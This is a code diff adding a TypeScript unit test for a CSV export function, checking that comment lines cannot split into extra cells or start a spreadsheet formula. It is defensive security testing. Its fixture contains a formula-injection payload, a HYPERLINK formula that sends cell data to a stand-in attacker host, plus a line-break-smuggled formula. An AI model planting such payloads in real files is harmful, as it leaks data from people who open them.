@@ -53,7 +53,45 @@ describe("csvDocument", () => {
         expect(text).toBe("﻿# Project: Recipe Box\r\nsource,visitors\r\nReddit,3\r\n(direct),\r\n");
         expect(csvLine(["a", 1])).toBe("a,1");
     });
+
+    // A comment carries a project's name and the filters, which come from the
+    // address: a comma or a line break in one must not start a cell a
+    // spreadsheet runs as a formula.
+    it("keeps each comment one cell, whatever its text", () => {
+        const text = csvDocument({
+            comments: [
+                'Project: Acme,=HYPERLINK("https://evil.example/?d="&A9)',
+                "Filters: x\r\n=2+2",
+            ],
+            header: ["source"],
+            rows: [],
+        });
+        const cells = rfc4180(text.slice(1));
+        expect(cells.slice(0, 2).map((row) => row.length)).toEqual([1, 1]);
+        expect(cells[0]![0]).toBe('# Project: Acme,=HYPERLINK("https://evil.example/?d="&A9)');
+        expect(cells.flat().filter((cell) => /^[=+\-@]/.test(cell))).toEqual([]);
+    });
 });
+
+/** Rows of cells, read as a spreadsheet reads RFC 4180. */
+function rfc4180(text: string): string[][] {
+    const rows: string[][] = [[]];
+    let cell = "";
+    let quoted = false;
+    for (let i = 0; i < text.length; i += 1) {
+        const char = text[i]!;
+        if (quoted) {
+            if (char === '"' && text[i + 1] === '"') ((cell += '"'), (i += 1));
+            else if (char === '"') quoted = false;
+            else cell += char;
+        } else if (char === '"') quoted = true;
+        else if (char === ",") (rows.at(-1)!.push(cell), (cell = ""));
+        else if (char === "\r" && text[i + 1] === "\n")
+            (rows.at(-1)!.push(cell), (cell = ""), rows.push([]), (i += 1));
+        else cell += char;
+    }
+    return rows.filter((row) => row.length > 0);
+}
 
 describe("fileSlug", () => {
     it("makes a name safe for a file", () => {
